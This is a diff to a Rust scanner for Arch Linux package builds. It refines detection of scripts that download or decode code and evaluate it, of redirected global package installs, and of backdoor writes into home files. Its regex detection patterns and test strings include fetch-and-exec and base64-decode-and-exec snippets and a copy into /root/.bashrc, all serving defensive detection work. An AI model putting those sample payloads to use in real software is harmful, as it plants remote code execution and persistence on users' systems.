@@ -196,33 +196,98 @@ fn script_language(name: &str, content: &str) -> bool {
 /// through `subprocess` is ordinary, so shelling out does not count; only
 /// evaluating code does.
 fn file_fetch_or_decode_exec(content: &str) -> Option<(&'static str, String)> {
+    // Builtin evaluation only: `re.compile(`, `json.load(`, `def compile` and
+    // `x.exec_module(` are method calls or definitions, not eval.
     static EXEC: LazyLock<Regex> = LazyLock::new(|| {
-        Regex::new(r"\bexec\s*\(|\beval\s*[\(\$]|\bcompile\s*\(|marshal\.loads|\bFunction\s*\(|vm\.run|runInThisContext|instance_eval|\bloadstring\s*\(|\bload\s*\(\s*[a-z_]").unwrap()
+        Regex::new(r"(?:^|[^.\w])(?:exec|eval|compile|loadstring|Function|instance_eval)\s*\(|marshal\.loads|vm\.run|runInThisContext|(?:^|[^.\w])eval\s+\$").unwrap()
     });
-    let line = content.lines().find(|l| EXEC.is_match(l))?.trim().to_string();
-    let what = inline_fetch_or_decode_exec(content)?;
-    Some((what, line))
+    static FETCH: LazyLock<Regex> = LazyLock::new(|| {
+        Regex::new(r"urlopen|requests\.(get|post)|http\.client|LWP|HTTP::Tiny|https?\.get|\bfetch\(|open-uri|URI\.open|Net::HTTP|IO::Socket|file_get_contents\(\s*['\x22]https?:").unwrap()
+    });
+    static DECODE: LazyLock<Regex> = LazyLock::new(|| {
+        Regex::new(r"b64decode|decodebytes|unhexlify|fromhex|zlib\.decompress|marshal\.loads|decode_base64|atob\(|Buffer\.from\([^)]*base64").unwrap()
+    });
+    static ASSIGN: LazyLock<Regex> = LazyLock::new(|| {
+        Regex::new(r"^\s*(?:(?:my|local|let|const|var)\s+)?\$?([A-Za-z_]\w*)\s*=[^=]").unwrap()
+    });
+
+    // Names that hold downloaded or decoded data, followed through plain
+    // assignments (`r = urlopen(u)`, `body = r.read()`).
+    let mut tainted: Vec<(String, &'static str)> = Vec::new();
+    let origin = |l: &str, tainted: &[(String, &'static str)]| -> Option<&'static str> {
+        if FETCH.is_match(l) {
+            return Some("downloads and executes code");
+        }
+        if DECODE.is_match(l) {
+            return Some("decodes and executes code");
+        }
+        tainted.iter().find(|(n, _)| mentions(l, n)).map(|(_, w)| *w)
+    };
+    for _ in 0..4 {
+        let before = tainted.len();
+        for l in content.lines() {
+            if let Some(c) = ASSIGN.captures(l) {
+                let name = c[1].to_string();
+                if tainted.iter().any(|(n, _)| *n == name) {
+                    continue;
+                }
+                let rhs = &l[c.get(0).unwrap().end() - 1..];
+                if let Some(w) = origin(rhs, &tainted) {
+                    tainted.push((name, w));
+                }
+            }
+        }
+        if tainted.len() == before {
+            break;
+        }
+    }
+    content.lines().find_map(|l| {
+        EXEC.find(l)?;
+        let what = origin(l, &tainted)?;
+        Some((what, l.trim().to_string()))
+    })
+}
+
+/// `name` used as an identifier in `line`.
+fn mentions(line: &str, name: &str) -> bool {
+    line.match_indices(name).any(|(i, _)| {
+        let ok = |c: Option<char>| !c.is_some_and(|c| c.is_alphanumeric() || c == '_');
+        ok(line[..i].chars().next_back()) && ok(line[i + name.len()..].chars().next())
+    })
 }
 
 /// A committed non-shell script the build runs (`python3 helper.py`,
 /// `node fix.js`, `./helper` with a python shebang) that downloads or decodes
 /// code and evaluates it. Moving the payload out of shell would otherwise
 /// skip every check.
+/// The PKGBUILD command that runs or sources the committed file `name`:
+/// through an interpreter (`python3 x.py`, `bash x`), directly (`./x`), or
+/// `source`/`.`.
+fn build_command_running(name: &str, pkgbuild: &str) -> Option<ShellCommand> {
+    let base = shell_commands::basename(name);
+    let resolved = shell_commands::resolve_constants(pkgbuild);
+    let parsed = shell_commands::parse(&resolved);
+    parsed.commands.into_iter().find(|c| {
+        let (eff, args, _) = c.effective();
+        let via_interpreter = (INLINE_INTERPRETERS.contains(&eff.as_str())
+            || eff.starts_with("python3.")
+            || matches!(eff.as_str(), "sh" | "bash" | "dash" | "zsh" | "source" | "."))
+            && args.iter().any(|a| shell_commands::basename(a.trim_matches('"')) == base);
+        let direct = shell_commands::basename(&c.effective_program_path()) == base;
+        via_interpreter || direct
+    })
+}
+
+/// Whether the PKGBUILD runs or sources the committed file `name`.
+pub fn build_runs(name: &str, pkgbuild: &str) -> bool {
+    build_command_running(name, pkgbuild).is_some()
+}
+
 pub fn analyze_run_script(name: &str, content: &str, pkgbuild: &str, prefix: &str) -> Vec<Signal> {
     if !script_language(name, content) {
         return Vec::new();
     }
-    let base = shell_commands::basename(name);
-    let resolved = shell_commands::resolve_constants(pkgbuild);
-    let parsed = shell_commands::parse(&resolved);
-    let runs_it = parsed.commands.iter().find(|c| {
-        let (eff, args, _) = c.effective();
-        let via_interpreter = (INLINE_INTERPRETERS.contains(&eff.as_str()) || eff.starts_with("python3."))
-            && args.iter().any(|a| shell_commands::basename(a.trim_matches('"')) == base);
-        let direct = shell_commands::basename(&c.effective_program_path()) == base;
-        via_interpreter || direct
-    });
-    let Some(cmd) = runs_it else {
+    let Some(cmd) = build_command_running(name, pkgbuild) else {
         return Vec::new();
     };
     let Some((what, line)) = file_fetch_or_decode_exec(content) else {
@@ -506,7 +571,22 @@ pub fn analyze_build_text(content: &str, prefix: &str) -> Vec<Signal> {
                     .iter()
                     .any(|f| a == f || a.starts_with(&format!("{f}=")))
         });
-        if global && !into_package && package_manager_install(&eff_name, &eff_args) {
+        // `HOME=$srcdir gem install`, `export GEM_HOME=...`: the install
+        // goes where the build points it, not into the system or the home.
+        let redirected = {
+            let before_name = c.text.split_once(&format!(" {}", c.name_raw)).map_or("", |(b, _)| b);
+            let env_prefix = |s: &str| {
+                ["HOME=", "GEM_HOME=", "PYTHONUSERBASE=", "NPM_CONFIG_PREFIX=", "npm_config_prefix="]
+                    .iter()
+                    .any(|v| s.split_whitespace().any(|w| w.starts_with(v)))
+            };
+            env_prefix(before_name)
+                || resolved.lines().any(|l| {
+                    let l = l.trim_start();
+                    l.starts_with("export ") && env_prefix(&l[7..])
+                })
+        };
+        if global && !into_package && !redirected && package_manager_install(&eff_name, &eff_args) {
             out.push(
                 signal(prefix, "SA-GLOBAL-PKG-INSTALL", 90, format!("'{eff_name}' installs packages into the system or the user's home during the build, outside pacman's control"), c)
                     .with_role(SignalRole::Composition)
@@ -615,8 +695,18 @@ fn backdoor_checks(cmds: &[ShellCommand], prefix: &str) -> Vec<Signal> {
         let joined = args.join(" ");
         let payload = format!("{} {}", c.text, c.heredoc_text.as_deref().unwrap_or(""));
         let mut targets: Vec<String> = c.writes_to.clone();
-        if matches!(eff.as_str(), "tee" | "cp" | "install" | "ln" | "mv" | "sed") {
+        if matches!(eff.as_str(), "tee" | "sed") {
             targets.extend(args.iter().filter(|a| !a.starts_with('-')).cloned());
+        } else if matches!(eff.as_str(), "cp" | "install" | "ln" | "mv") {
+            // Only the destination is written: `-t DIR`, else the last operand.
+            // `mv /root/.config/x /etc/x` moves data out of a home.
+            let dest = args
+                .iter()
+                .position(|a| a == "-t" || a == "--target-directory")
+                .and_then(|i| args.get(i + 1))
+                .or_else(|| args.iter().find_map(|a| a.strip_prefix("--target-directory=").map(|_| a)))
+                .or_else(|| args.iter().rfind(|a| !a.starts_with('-')));
+            targets.extend(dest.cloned());
         }
         let writes = |needle: &str| targets.iter().any(|t| t.contains(needle));
 
@@ -721,6 +811,49 @@ fn dedupe(mut v: Vec<Signal>) -> Vec<Signal> {
 
 #[cfg(test)]
 mod tests {
+
+    #[test]
+    fn gem_install_with_home_pointed_into_the_build_is_not_global() {
+        let ids = |s: &str| analyze_build_text(s, "").into_iter().map(|s| s.id).collect::<Vec<_>>();
+        assert!(ids("build() {\n  gem install bundler\n}\n").contains(&"SA-GLOBAL-PKG-INSTALL".to_string()));
+        assert!(!ids("build() {\n  HOME=$srcdir/b gem install bundler -v 2.5\n}\n").contains(&"SA-GLOBAL-PKG-INSTALL".to_string()));
+        assert!(!ids("build() {\n  export GEM_HOME=\"$srcdir/vendor\"\n  gem install bundler\n}\n").contains(&"SA-GLOBAL-PKG-INSTALL".to_string()));
+    }
+
+    #[test]
+    fn moving_data_out_of_a_home_is_not_a_home_write() {
+        let gate = |s: &str| analyze_install_text(s, "IS-", "").iter().any(|s| s.id == "IS-P-INSTALL-BACKDOOR");
+        assert!(!gate("post_install() {\n  mv /root/.config/duo/x /etc/opt/duo/x\n}\n"));
+        assert!(gate("post_install() {\n  cp /usr/share/x/rc /root/.bashrc\n}\n"));
+        assert!(gate("post_install() {\n  install -t /root/.config/autostart /usr/share/x/a.desktop\n}\n"));
+    }
+
+    #[test]
+    fn file_eval_needs_downloaded_or_decoded_input() {
+        let gates = [
+            "import urllib.request\nexec(urllib.request.urlopen('http://x/p').read())\n",
+            "import requests\nr = requests.get(u)\nbody = r.text\nexec(body)\n",
+            "import base64\np = base64.b64decode(BLOB)\nexec(compile(p, 'x', 'exec'))\n",
+            "const r = await fetch(u)\nconst src = await r.text()\nnew Function(src)()\n",
+            "require 'open-uri'\neval(URI.open(u).read)\n",
+        ];
+        for g in gates {
+            assert!(file_fetch_or_decode_exec(g).is_some(), "{g}");
+        }
+        let clean = [
+            // electron: DEPS conditions, the download goes elsewhere
+            "r = requests.get(deps_url)\nreturn base64.b64decode(r.text)\nif not eval(dep['condition'], vars):\n",
+            "import re, requests\nP = re.compile(r'#x')\nrequests.get(u)\n",
+            "def compile(sources, cflags)\nend\nlib = compile(expand('x'), '-O2')\nNet::HTTP.get(u)\n",
+            "import json, base64\nm = json.load(f)\nbase64.b64encode(m)\n",
+            "import httpx\nassert cel.program(cel.compile('6 * 7')).evaluate({}) == 42\n",
+            "spec.loader.exec_module(mod)\nurlopen(u)\n",
+        ];
+        for c in clean {
+            assert!(file_fetch_or_decode_exec(c).is_none(), "{c}");
+        }
+    }
+
     use super::*;
 
     fn build_ids(src: &str) -> Vec<String> {
